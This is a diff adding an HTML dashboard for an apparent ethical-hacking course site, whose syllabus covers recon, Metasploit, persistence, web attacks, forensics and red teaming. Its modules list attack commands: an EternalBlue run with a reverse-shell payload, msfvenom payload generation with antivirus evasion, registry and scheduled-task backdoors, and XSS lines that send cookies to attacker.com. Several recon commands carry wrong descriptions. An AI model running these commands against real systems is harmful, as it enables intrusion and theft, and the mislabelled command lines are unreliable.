@@ -1,0 +1,861 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>KaliCypher | Command Center</title>
+    <style>
+        :root { --neon: #00ff41; --bg: #050505; --panel: #111; --gold: #ffd700; }
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Courier New', monospace; }
+        body { background: var(--bg); color: #eee; display: flex; height: 100vh; overflow: hidden; }
+
+        /* --- SIDEBAR & PROFILE --- */
+        .sidebar { width: 280px; background: #000; border-right: 1px solid #222; display: flex; flex-direction: column; padding: 20px; }
+        .profile-area { text-align: center; margin-bottom: 25px; border-bottom: 1px solid #222; padding-bottom: 20px; }
+        .avatar-container { position: relative; width: 80px; height: 80px; margin: 0 auto 10px; cursor: pointer; }
+        .profile-pic { width: 100%; height: 100%; border-radius: 50%; border: 2px solid var(--neon); object-fit: cover; }
+        .nav-item { padding: 12px; color: #666; text-decoration: none; font-size: 0.8rem; border-left: 3px solid transparent; cursor: pointer; transition: 0.3s; }
+        .nav-item:hover, .nav-item.active { color: var(--neon); background: #111; border-left-color: var(--neon); }
+        .lock-icon { float: right; color: var(--gold); font-size: 0.7rem; }
+
+        /* --- MAIN VIEW --- */
+        .main-view { flex: 1; padding: 30px; overflow-y: auto; background: radial-gradient(circle at top right, #111, #050505); }
+        .card { background: var(--panel); border: 1px solid #222; padding: 20px; margin-bottom: 20px; position: relative; }
+        .cta-btn { background: var(--neon); color: black; padding: 10px 20px; font-weight: bold; border: none; cursor: pointer; text-transform: uppercase; font-size: 0.8rem; }
+        .cta-btn:hover { box-shadow: 0 0 15px var(--neon); }
+
+        /* --- TERMINAL & MISSION STYLES --- */
+        .split-container { display: flex; height: 75vh; gap: 20px; }
+        .instruction-box { flex: 1; overflow-y: auto; border-left: 3px solid var(--neon); padding: 20px; background: #0a0a0a; }
+        .terminal-box { flex: 1.5; background: #000; border: 1px solid #333; display: flex; flex-direction: column; }
+        .term-header { background: #222; padding: 5px 15px; font-size: 0.7rem; color: #888; }
+        .term-body { flex: 1; padding: 15px; overflow-y: auto; color: #fff; font-size: 0.85rem; }
+        .term-input-row { display: flex; gap: 10px; color: var(--neon); }
+        .term-input-row input { background: transparent; border: none; color: white; outline: none; flex: 1; font-family: inherit; }
+
+        .locked-overlay { opacity: 0.4; filter: grayscale(1); pointer-events: none; }
+        
+        .hidden { display: none !important; }
+
+        /* --- RESPONSIVE DESIGN --- */
+        @media (max-width: 1024px) {
+            .sidebar { width: 220px; padding: 15px; }
+            .main-view { padding: 20px; }
+            .split-container { height: 60vh; gap: 15px; }
+        }
+
+        @media (max-width: 768px) {
+            body { flex-direction: column; }
+            .sidebar { 
+                width: 100%; 
+                flex-direction: row; 
+                align-items: center;
+                padding: 15px;
+                border-right: none;
+                border-bottom: 1px solid #222;
+                max-height: 100px;
+                overflow-x: auto;
+            }
+            
+            .profile-area { 
+                margin-bottom: 0; 
+                border-bottom: none; 
+                padding-bottom: 0;
+                display: flex;
+                align-items: center;
+                gap: 15px;
+                margin-right: 20px;
+                border-right: 1px solid #222;
+                padding-right: 20px;
+            }
+            
+            .avatar-container { 
+                width: 50px; 
+                height: 50px; 
+                margin: 0;
+            }
+            
+            #displayCodename { font-size: 0.75rem; }
+            
+            nav { 
+                display: flex; 
+                gap: 5px;
+                flex: 1;
+                overflow-x: auto;
+            }
+            
+            .nav-item { 
+                padding: 8px 10px;
+                font-size: 0.65rem;
+                white-space: nowrap;
+                border-left: none;
+                border-bottom: 2px solid transparent;
+            }
+            
+            .nav-item:hover, .nav-item.active { 
+                border-bottom-color: var(--neon);
+                border-left: none;
+            }
+            
+            .main-view { 
+                flex: 1; 
+                padding: 15px;
+                overflow-y: auto;
+            }
+            
+            .split-container { 
+                flex-direction: column;
+                height: auto;
+                gap: 15px;
+            }
+            
+            .instruction-box { flex: 1; }
+            .terminal-box { flex: 1; }
+            
+            .card { padding: 15px; margin-bottom: 15px; }
+            .cta-btn { padding: 8px 15px; font-size: 0.75rem; }
+            
+            h1 { font-size: 1.5rem; }
+            h2 { font-size: 1.2rem; }
+            h3 { font-size: 1rem; }
+        }
+
+        @media (max-width: 480px) {
+            .sidebar { 
+                flex-direction: column;
+                align-items: center;
+                max-height: none;
+                padding: 10px;
+            }
+            
+            .profile-area { 
+                width: 100%;
+                flex-direction: column;
+                margin-bottom: 10px;
+                border-right: none;
+                border-bottom: 1px solid #222;
+                text-align: center;
+                padding-right: 0;
+                padding-bottom: 10px;
+            }
+            
+            .avatar-container { 
+                width: 60px;
+                height: 60px;
+            }
+            
+            nav { 
+                flex-direction: column;
+                gap: 0;
+                width: 100%;
+                overflow-x: visible;
+            }
+            
+            .nav-item { 
+                width: 100%;
+                padding: 10px;
+                font-size: 0.7rem;
+                text-align: center;
+                border-bottom: 1px solid #222;
+            }
+            
+            .main-view { 
+                padding: 10px;
+            }
+            
+            .split-container { 
+                height: auto;
+            }
+            
+            .instruction-box { 
+                padding: 15px;
+                border-left: none;
+                border-top: 3px solid var(--neon);
+            }
+            
+            .card { 
+                padding: 12px;
+                margin-bottom: 12px;
+            }
+            
+            .cta-btn { 
+                padding: 6px 12px;
+                font-size: 0.65rem;
+                width: 100%;
+            }
+            
+            .term-body { 
+                font-size: 0.7rem;
+                padding: 10px;
+            }
+            
+            h1 { font-size: 1.2rem; }
+            h2 { font-size: 1rem; }
+            h3 { font-size: 0.9rem; }
+            
+            p { font-size: 0.85rem; }
+        }
+
+        @media (max-width: 375px) {
+            .sidebar { 
+                padding: 8px;
+            }
+            
+            .profile-area { 
+                margin-bottom: 8px;
+                padding-bottom: 8px;
+            }
+            
+            .avatar-container { 
+                width: 50px;
+                height: 50px;
+            }
+            
+            .nav-item { 
+                padding: 8px;
+                font-size: 0.6rem;
+            }
+            
+            .main-view { 
+                padding: 8px;
+            }
+            
+            .card { 
+                padding: 10px;
+                margin-bottom: 10px;
+            }
+            
+            h1 { font-size: 1rem; }
+            h2 { font-size: 0.9rem; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="sidebar">
+        <div class="profile-area">
+            <div class="avatar-container" onclick="document.getElementById('fileInput').click()">
+                <img src="https://api.dicebear.com" id="userAvatar" class="profile-pic">
+                <input type="file" id="fileInput" hidden accept="image/*" onchange="previewImage(event)">
+            </div>
+            <div id="displayCodename" style="font-size: 0.9rem; color: white;">GHOST_ZERO</div>
+            <div style="font-size: 0.6rem; color: var(--neon); margin-top: 5px;">RANK: SCRIPT_KIDDIE</div>
+        </div>
+
+        <nav>
+            <div class="nav-item active" onclick="loadView('home')">DASHBOARD_HOME</div>
+            <div class="nav-item" onclick="loadView('academy')">ACADEMY_SYLLABUS</div>
+            <div class="nav-item" onclick="loadView('mission')">ACTIVE_MISSION</div>
+            <div class="nav-item" onclick="loadView('sandbox')">KALI_SANDBOX</div>
+            <div class="nav-item" onclick="loadView('chat')">PRO_CHAT <span class="lock-icon">🔒</span></div>
+            <div class="nav-item" onclick="loadView('leaderboard')">LEADERBOARD</div>
+            <div class="nav-item" onclick="loadView('exam')">CERTIFICATION <span class="lock-icon">🔒</span></div>
+            <div class="nav-item" onclick="loadView('settings')">SETTINGS</div>
+            <div class="nav-item" style="margin-top: 40px; color: #ff4444;" onclick="window.location.href='index.html'">LOGOUT</div>
+        </nav>
+    </div>
+
+    <div class="main-view" id="content">
+        <!-- Default Content (Home) -->
+    </div>
+
+    <script>
+        const views = {
+            home: `
+                <h1>WELCOME_OPERATOR</h1>
+                <div class="card" style="margin-top:20px;">
+                    <h3>CURRENT_PROGRESS</h3>
+                    <p style="color:var(--neon); font-size:1.5rem; margin:10px 0;">1,250 XP</p>
+                    <button class="cta-btn" onclick="loadView('mission')">RESUME_MISSION_05</button>
+                </div>`,
+            
+            academy: `
+                <h1>ACADEMY_SYLLABUS</h1>
+                <p style="font-size:0.8rem; color:#888; margin-bottom:20px;">Click any course to expand and view detailed notes.</p>
+                
+                <!-- 01. Network Reconnaissance (FREE) -->
+                <div style="background:var(--panel); border:1px solid #222; margin-bottom:15px;">
+                    <div style="padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;" onclick="document.getElementById('net-recon-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('net-recon-content').classList.contains('hidden') ? '▼' : '▲';">
+                        <span style="color:var(--neon); font-weight:bold;">01. NETWORK_RECONNAISSANCE</span>
+                        <span style="display:flex; gap:10px; align-items:center;"><span style="background:rgba(0,255,65,0.2); color:var(--neon); padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;">FREE</span><span class="expand-icon" style="color:#666;">▼</span></span>
+                    </div>
+                    <div id="net-recon-content" class="hidden" style="padding:20px; border-top:1px solid #222; background:#0a0a0a;">
+                        <h2>What is Network Reconnaissance?</h2>
+                        <p>Network Reconnaissance(often called Recon)is the process of gathering information about a target network before attempting any attack or security test.</p> <br>
+                     <p>Think of it like a thief studying a building before entering-but in ethical hacking, the goal is to identify vulnerabilities so they can be fixed.</p> <br>
+
+                     <h2 style="margin-top:20px;">In penetration testing,recon is the first phase.</h2>
+                    
+                     <h3 style="margin-top:15px;">Typical information gathered</h3><br>
+
+                        <ul>
+                            <li><strong>IP addresses:</strong> 
+                                The digital breadcrumbs that lead an attacker to the "front door" of a target system.</li><br>
+                            <li><strong>Domain names:</strong> This is the first thing a researcher looks at. They provide context that a raw IP address cannot.</li><br>
+                            <li><strong>Network ranges:</strong> Network ranges are the boundaries that define a specific "neighborhood" of IP addresses.</li><br>
+                            <li><strong>Open ports and services:</strong> What software is running and potentially vulnerable</li><br>
+                            <li><strong>Operating system:</strong> Knowing the OS helps tailor attacks</li><br>
+                            <li><strong>Employee info:</strong> Social media can reveal names, roles, and email formats for spear phishing</li><br>
+                            <li><strong>Subdomains:</strong> Hidden entry points like dev.example.com or api.example.com</li><br>
+                           <li><strong>Server technologies:</strong> Server technologies refer to the combination of hardware and software that provides services to other devices(clients).</li><br>
+                           <li><strong>Security weaknesses:</strong> These are the flaws that allows an observer to gain more information than they should, or eventually, gain unathorized access.</li><br>
+                        
+                        <h3 style="margin-top:15px;">Why Reconnaissance is important</h3><br>
+                        <p>Without reconnaissance, a hacker is basically blind.</p> 
+
+                        <p> Recon helps to:</p> <br>
+                        <ul>
+                            <li><strong>Identify attack vectors:</strong> Recon helps to identify potential attack vectors, which are the paths or methods that an attacker can use to gain unauthorized access to a system or network.</li> <br>
+                            <li><strong>Tailor attacks:</strong> By understanding the target's technologies and vulnerabilities, attackers can craft more effective exploits.</li> <br>
+                            <li><strong>Avoid detection:</strong> Recon can reveal security measures in place, allowing attackers to plan around them.</li> <br>
+                            <li><strong>Save time:</strong> A well-conducted recon can save time by focusing efforts on the most promising targets and techniques.</li> <br>
+                            <li><strong>Gain competitive advantage:</strong> In a red team vs blue team scenario, the team that conducts better recon often has the upper hand.</li> <br>
+                            <li><strong>Build a comprehensive attack plan:</strong> Recon provides the necessary information to build a detailed attack plan, increasing the chances of success.</li><br>
+                            <li><strong>Understand the target's environment:</strong> Recon helps to understand the target's environment, including its network architecture, security measures, and potential vulnerabilities.</li><br>
+                            <li><strong>Identify potential entry points:</strong> Recon helps to identify potential entry points, such as open ports, vulnerable software, and misconfigurations, that can be exploited to gain access to the target system.</li><br>
+                        </ul>
+
+                        <p style="margin-top:15px;">In summary, reconnaissance is a critical step in the ethical hacking process that provides valuable information about a target system or network. It helps to identify potential attack vectors, tailor attacks, avoid detection, save time, gain competitive advantage, build a comprehensive attack plan, understand the target's environment, and identify potential entry points.</p>
+                        
+                        <h3 style="margin-top:15px;">Types of Reconnaissance</h3><br>
+                        <p>Passive Reconnaissance</p><br>
+                        <p>Information is gathered without directly interacting with the target system.</p><br>
+                        <p>This is very stealthy</p><br>
+                        <p>Examples include:</p><br>
+                        <ul>
+                            <li><code>ping example.com</code> - Searching Google</li><br>
+                            <li><code>traceroute example.com</code> - Looking at public records</li><br>                          <li><code>arp-scan -l</code> - DNS lookups</li><br>
+                            <li><code>masscan 10.0.0.0/24 -p 1-10000</code> - Social media research</li><br>
+                            <li><code>theHarvester -d example.com -b all</code> - Whois records</li><br>
+                            <li><code>shodan search apache</code> - Data leaks</li><br>
+                        </ul>
+
+
+                        <p>Tools</p><br>
+                        <ul>
+                            <li><code>Maltego</code></li>
+                            <li><code>theHarvester</code></li>
+                            <li><code>Shodan</code></li>
+                            <li><code>Recon-ng</code></li>
+                        </ul>
+
+                        <h3 style="margin-top:15px;">Active Reconnaissance</h3><br>
+                        <p>Involves directly interacting with the target system to gather information. This can be more effective but also more likely to trigger alarms.</p><br>
+
+                        p>Examples:</p><br>
+                        <ul>
+                            <li><code>nmap -sS example.com</code> - Port scanning</li><br>
+                            <li><code>nmap -O example.com</code> - Network scanning</li><br>
+                            <li><code>nmap --script vuln example.com</code> - Banner grabbing</li><br>
+                            <li><code>dirb http://example.com/</code> - Service detection</li><br>
+                            <li><code>whatweb example.com</code> - Web server fingerprinting</li><br>
+
+                            <p>Tools:</p><br>
+                            <li><code>Nmap</code></li>
+                             <li><code>Wireshark</code></li>
+                              <li><code>Netcat</code></li>
+
+                        </ul><br>
+
+                        <p> Active recon is more powerful but easier to detect.</p><br>
+
+
+
+                        <h4 style="margin-top:15px;">Module 3: Subdomain Discovery</h4>
+                        <p>Main site is secure, but subdomains (api.example.com, dev.example.com) are often vulnerable!</p>
+                        <ul>
+                            <li><code>sublist3r -d example.com</code> - Find all subdomains</li>
+                            <li><code>amass enum -d example.com</code> - Advanced enumeration</li>
+                            <li><code>nmap --script dns-brute example.com</code> - Brute force subdomains</li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Practice Terminal - Try These Commands:</h4>
+                        <div style="background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;">
+                            <div style="color:#888; font-size:0.7rem; margin-bottom:5px;">recon@kali:~$</div>\n                            <input type="text" placeholder="Try: whois google.com || dig google.com" style="width:100%; background:#000; border:none; color:var(--neon); padding:5px; font-size:0.85rem; font-family:monospace;">
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- 02. Exploitation and Payload (PAID) -->
+                <div style="background:var(--panel); border:1px solid #222; margin-bottom:15px;">
+                    <div style="padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;" onclick="document.getElementById('exploit-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('exploit-content').classList.contains('hidden') ? '▼' : '▲';">
+                        <span style="color:var(--neon); font-weight:bold;">02. EXPLOITATION_AND_PAYLOAD</span>
+                        <span style="display:flex; gap:10px; align-items:center;"><span style="background:rgba(255,215,0,0.2); color:var(--gold); padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;">PREMIUM</span><span class="expand-icon" style="color:#666;">▼</span></span>
+                    </div>
+                    <div id="exploit-content" class="hidden" style="padding:20px; border-top:1px solid #222; background:#0a0a0a;">
+                        <h4>Course Overview</h4>
+                        <p>Convert vulnerabilities into access using Metasploit - the most powerful hacking framework with thousands of exploits and tools.</p>
+                        <p><strong>Video Tutorial:</strong> <a href="https://youtu.be/VIDEO_EXPLOIT" target="_blank" style="color:var(--neon);">Watch on YouTube</a></p>
+                        
+                        <h4 style="margin-top:15px;">Module 1: Metasploit Framework Basics</h4>
+                        <ul>
+                            <li><code>msfconsole</code> - Start Metasploit framework</li>
+                            <li><code>search smb</code> - Find exploits related to SMB</li>
+                            <li><code>info exploit/windows/smb/ms17_010_eternalblue</code> - View exploit details</li>
+                            <li><code>use exploit/windows/smb/ms17_010_eternalblue</code> - Select an exploit</li>
+                            <li><code>show options</code> - Display required settings</li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Module 2: Running an Exploit</h4>
+                        <div style="background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;">
+                            <div style="color:#888; font-size:0.7rem; margin-bottom:5px;">msf exploit(eternalblue) ></div>
+                            <div style="color:var(--neon); font-size:0.8rem; font-family:monospace; line-height:1.8;">
+                                set RHOSTS 192.168.1.100<br>\n                                set PAYLOAD windows/meterpreter/reverse_tcp<br>\n                                set LHOST 192.168.1.50<br>\n                                set LPORT 4444<br>\n                                exploit
+                            </div>
+                        </div>
+                        
+                        <h4 style="margin-top:15px;">Module 3: Meterpreter Commands</h4>
+                        <p>Advanced shell with special commands for post-exploitation:</p>
+                        <ul>
+                            <li><code>shell</code> - Get normal command prompt</li>
+                            <li><code>screenshot</code> - Capture victim's screen</li>
+                            <li><code>webcam_snap</code> - Take webcam photo</li>
+                            <li><code>download C:\\passwords.txt</code> - Steal files</li>
+                            <li><code>getsystem</code> - Escalate to SYSTEM privilege</li>
+                            <li><code>hashdump</code> - Extract password hashes</li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Module 4: Payload Generation (msfvenom)</h4>
+                        <ul>
+                            <li><code>msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f exe -o shell.exe</code> - Generate exe payload</li>
+                            <li><code>msfvenom -p php/reverse_php LHOST=192.168.1.50 LPORT=4444 -o shell.php</code> - Generate PHP payload</li>
+                            <li><code>-e shikata_ga_nai</code> - Encode to bypass antivirus</li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Practice Terminal:</h4>
+                        <div style="background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;">
+                            <div style="color:#888; font-size:0.7rem; margin-bottom:5px;">msf></div>
+                            <input type="text" placeholder="Try: msfconsole" style="width:100%; background:#000; border:none; color:var(--neon); padding:5px; font-size:0.85rem; font-family:monospace;">
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- 03. Advanced Persistent Threats (PAID) -->
+                <div style="background:var(--panel); border:1px solid #222; margin-bottom:15px;">
+                    <div style="padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;" onclick="document.getElementById('apt-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('apt-content').classList.contains('hidden') ? '▼' : '▲';">
+                        <span style="color:var(--neon); font-weight:bold;">03. ADVANCED_PERSISTENT_THREATS</span>
+                        <span style="display:flex; gap:10px; align-items:center;"><span style="background:rgba(255,215,0,0.2); color:var(--gold); padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;">PREMIUM</span><span class="expand-icon" style="color:#666;">▼</span></span>
+                    </div>
+                    <div id="apt-content" class="hidden" style="padding:20px; border-top:1px solid #222; background:#0a0a0a;">
+                        <h4>Course Overview</h4>
+                        <p>Learn how nation-state actors maintain long-term access for years. Master persistence, privilege escalation, lateral movement, and anti-forensics used by APT groups.</p>
+                        <p><strong>Video Tutorial:</strong> <a href="https://youtu.be/VIDEO_APT" target="_blank" style="color:var(--neon);">Watch on YouTube</a></p>
+                        
+                        <h4 style="margin-top:15px;">Module 1: Persistence Mechanisms</h4>
+                        <p>Stay inside the system even after reboot or OS update:</p>
+                        <ul>
+                            <li><code>reg add HKCU\\Run /v Update /d C:\\malware.exe</code> - Registry persistence (Windows)</li>
+                            <li><code>schtasks /create /tn Windows /tr C:\\evil.exe /sc hourly</code> - Scheduled task backdoor</li>
+                            <li><code>/etc/cron.d/</code> - Cron jobs for Linux persistence</li>
+                            <li><strong>WMI, service installation, DLL injection, rootkits</strong></li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Module 2: Privilege Escalation</h4>
+                        <ul>
+                            <li><code>whoami</code> - Check current privilege level</li>
+                            <li><code>systeminfo</code> - Find OS vulnerabilities</li>
+                            <li><code>juicypotato -l 1337 -p cmd.exe</code> - Service to SYSTEM escalation</li>
+                            <li><code>getsystem</code> - Metasploit auto-escalation</li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Module 3: Lateral Movement</h4>
+                        <ul>
+                            <li><code>psexec.py admin@target-dc.com -c cmd.exe</code> - Remote command execution</li>
+                            <li><code>Pass-the-hash</code> - Use stolen NTLM hashes</li>
+                            <li><code>Kerberoasting</code> - Extract service tickets, crack offline</li>
+                            <li><code>BloodHound</code> - Map AD trust relationships</li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Module 4: Living Off the Land (LOLBin)</h4>
+                        <p>Use legitimate Windows tools to avoid detection:</p>
+                        <ul>
+                            <li><code>powershell -enc [base64]</code> - Execute encoded commands</li>
+                            <li><code>wmic.exe process call create \"cmd.exe\"</code> - WMI command execution</li>
+                            <li><code>mshta.exe</code> - Execute HTML files with privileges</li>
+                        </ul>
+                        
+                        <h4 style="margin-top:15px;">Practice Terminal:</h4>
+                        <div style="background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;">
+                            <div style="color:#888; font-size:0.7rem; margin-bottom:5px;\">apt@lab:~$</div>
+                            <input type="text" placeholder=\"Try: whoami && systeminfo\" style=\"width:100%; background:#000; border:none; color:var(--neon); padding:5px; font-size:0.85rem; font-family:monospace;\">
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- 04. Web Application Security (PAID) -->
+                <div style=\"background:var(--panel); border:1px solid #222; margin-bottom:15px;\">
+                    <div style=\"padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;\" onclick=\"document.getElementById('web-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('web-content').classList.contains('hidden') ? '▼' : '▲';\">
+                        <span style=\"color:var(--neon); font-weight:bold;\">04. WEB_APPLICATION_SECURITY</span>
+                        <span style=\"display:flex; gap:10px; align-items:center;\"><span style=\"background:rgba(255,215,0,0.2); color:var(--gold); padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;\">PREMIUM</span><span class=\"expand-icon\" style=\"color:#666;\">▼</span></span>
+                    </div>
+                    <div id=\"web-content\" class=\"hidden\" style=\"padding:20px; border-top:1px solid #222; background:#0a0a0a;\">
+                        <h4>Course Overview</h4>
+                        <p>Web applications are the #1 attack surface. Master OWASP Top 10 vulnerabilities affecting 90% of web apps: SQL injection, XSS, CSRF, authentication bypass.</p>
+                        <p><strong>Video Tutorial:</strong> <a href="https://youtu.be/VIDEO_WEB" target="_blank" style="color:var(--neon);">Watch on YouTube</a></p>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 1: SQL Injection</h4>
+                        <p>Your input is directly used in database queries without validation. Attackers can read, modify, delete data.</p>
+                        <ul>
+                            <li><code>curl http://target.com/search.php?q=test' OR '1'='1</code> - Authentication bypass</li>
+                            <li><code>sqlmap -u \"http://target.com/search?q=test\" --dbs</code> - Automated SQL injection</li>
+                            <li>Example payloads: <code>' OR '1'='1</code>, <code>' UNION SELECT username,password</code></li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 2: Cross-Site Scripting (XSS)</h4>
+                        <p>Inject JavaScript to steal user cookies and sessions:</p>
+                        <ul>
+                            <li><code>&lt;script&gt;fetch('http://attacker.com/steal?c='+document.cookie)&lt;/script&gt;</code></li>
+                            <li><code>&lt;img src=x onerror=\"alert('XSS')\"&gt;</code> - Image-based XSS</li>
+                            <li><code>&lt;svg onload=\"fetch('http://attacker.com/log?c='+document.cookie)\"&gt;</code></li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 3: CSRF - Forging Requests</h4>
+                        <p>Make user's browser execute unauthorized actions (transfer money, change password):</p>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:var(--neon); font-size:0.75rem; font-family:monospace;\">
+                                Victim logged into bank.com<br>\n                                Attacker page has: &lt;img src=\"http://bank.com/transfer?to=attacker&amount=1000\"&gt;<br>\n                                Browser automatically makes transfer!
+                            </div>
+                        </div>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 4: Authentication Bypass</h4>
+                        <ul>
+                            <li><code>hydra -l admin -P rockyou.txt http://target.com/login</code> - Brute force login</li>
+                            <li>Try default credentials: admin/admin, admin/password</li>
+                            <li>Weak JWT tokens, magic hashes, SQL injection auth bypass</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Practice Terminal:</h4>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:#888; font-size:0.7rem; margin-bottom:5px;\">pentester@web:~$</div>
+                            <input type=\"text\" placeholder=\"Try: curl -I http://example.com\" style=\"width:100%; background:#000; border:none; color:var(--neon); padding:5px; font-size:0.85rem; font-family:monospace;\">
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- 05. Forensics and Incident Response (PAID) -->
+                <div style=\"background:var(--panel); border:1px solid #222; margin-bottom:15px;\">
+                    <div style=\"padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;\" onclick=\"document.getElementById('dfir-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('dfir-content').classList.contains('hidden') ? '▼' : '▲';\">
+                        <span style=\"color:var(--neon); font-weight:bold;\">05. FORENSICS_AND_INCIDENT_RESPONSE</span>
+                        <span style=\"display:flex; gap:10px; align-items:center;\"><span style=\"background:rgba(255,215,0,0.2); color:var(--gold); padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;\">PREMIUM</span><span class=\"expand-icon\" style=\"color:#666;\">▼</span></span>
+                    </div>
+                    <div id=\"dfir-content\" class=\"hidden\" style=\"padding:20px; border-top:1px solid #222; background:#0a0a0a;\">
+                        <h4>Course Overview</h4>
+                        <p>Investigate cyber attacks, find evidence, recover deleted data, and respond to incidents. DFIR specialists earn $120k+ and are in high demand.</p>
+                        <p><strong>Video Tutorial:</strong> <a href="https://youtu.be/VIDEO_DFIR" target="_blank" style="color:var(--neon);">Watch on YouTube</a></p>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 1: First Response</h4>
+                        <p><strong>GOLDEN RULE:</strong> Document everything before touching systems!</p>
+                        <ul>
+                            <li><code>date</code> - Current system time</li>
+                            <li><code>uptime</code> - How long system running</li>
+                            <li><code>who</code> - Logged in users</li>
+                            <li><code>netstat -tuln</code> - Network connections</li>
+                            <li><code>ps aux</code> - Running processes</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 2: Memory Forensics</h4>
+                        <p>RAM contains passwords, encryption keys, malware code, login sessions:</p>
+                        <ul>
+                            <li><code>sudo dd if=/dev/mem of=memory.bin</code> - Dump memory (Linux)</li>
+                            <li><code>volatility -f memory.bin imageinfo</code> - Analyze dump</li>
+                            <li><code>volatility -f memory.bin -p Win10x64 pslist</code> - List processes</li>
+                            <li><code>volatility -f memory.bin -p Win10x64 hashdump</code> - Extract password hashes</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 3: Disk Forensics</h4>
+                        <ul>
+                            <li><code>sudo dd if=/dev/sda of=disk_image.iso</code> - Create forensic image</li>
+                            <li><code>sudo fls -r disk_image.iso</code> - List files including deleted</li>
+                            <li><code>strings disk_image.iso | grep password</code> - Find keywords</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 4: Log Analysis</h4>
+                        <ul>
+                            <li><code>grep -i \"Failed\" /var/log/auth.log</code> - Failed login attempts (bruteforce indicator)</li>
+                            <li><code>grep \"sudo\" /var/log/auth.log</code> - Privilege escalation</li>
+                            <li><code>last -f /var/log/wtmp</code> - Login/logout history</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Practice Terminal:</h4>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:#888; font-size:0.7rem; margin-bottom:5px;\">dfir@lab:~$</div>
+                            <input type=\"text\" placeholder=\"Try: date && uptime && ps aux\" style=\"width:100%; background:#000; border:none; color:var(--neon); padding:5px; font-size:0.85rem; font-family:monospace;\">
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- 06. Red Team Operations (PREMIUM) -->
+                <div style=\"background:var(--panel); border:1px solid #222; margin-bottom:15px;\">
+                    <div style=\"padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;\" onclick=\"document.getElementById('redteam-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('redteam-content').classList.contains('hidden') ? '▼' : '▲';\">
+                        <span style=\"color:var(--neon); font-weight:bold;\">06. RED_TEAM_OPERATIONS</span>
+                        <span style=\"display:flex; gap:10px; align-items:center;\"><span style=\"background:rgba(255,0,0,0.2); color:#ff4444; padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;\">ELITE</span><span class=\"expand-icon\" style=\"color:#666;\">▼</span></span>
+                    </div>
+                    <div id=\"redteam-content\" class=\"hidden\" style=\"padding:20px; border-top:1px solid #222; background:#0a0a0a;\">
+                        <h4>Course Overview</h4>
+                        <p>Orchestrate complete attack campaigns. Red teams are hired to test companies' defenses realistically. Top-tier skill, $200k+ jobs available.</p>
+                        <p><strong>Video Tutorial:</strong> <a href="https://youtu.be/VIDEO_REDTEAM" target="_blank" style="color:var(--neon);">Watch on YouTube</a></p>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 1: Red Team Planning</h4>
+                        <ul>
+                            <li><strong>Rules of Engagement:</strong> Written agreement on scope, timeframe, escalation procedures</li>
+                            <li><strong>Objectives:</strong> Clear goals (steal data, gain admin, maintain access 30 days)</li>
+                            <li><strong>Deconfliction:</strong> Coordinate with blue team to avoid interfering</li>
+                            <li><strong>Timeline:</strong> 1 week? 1 month? 1 year?</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 2: Multi-Stage Attack Chain</h4>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:var(--neon); font-size:0.75rem; font-family:monospace; line-height:1.8;\">
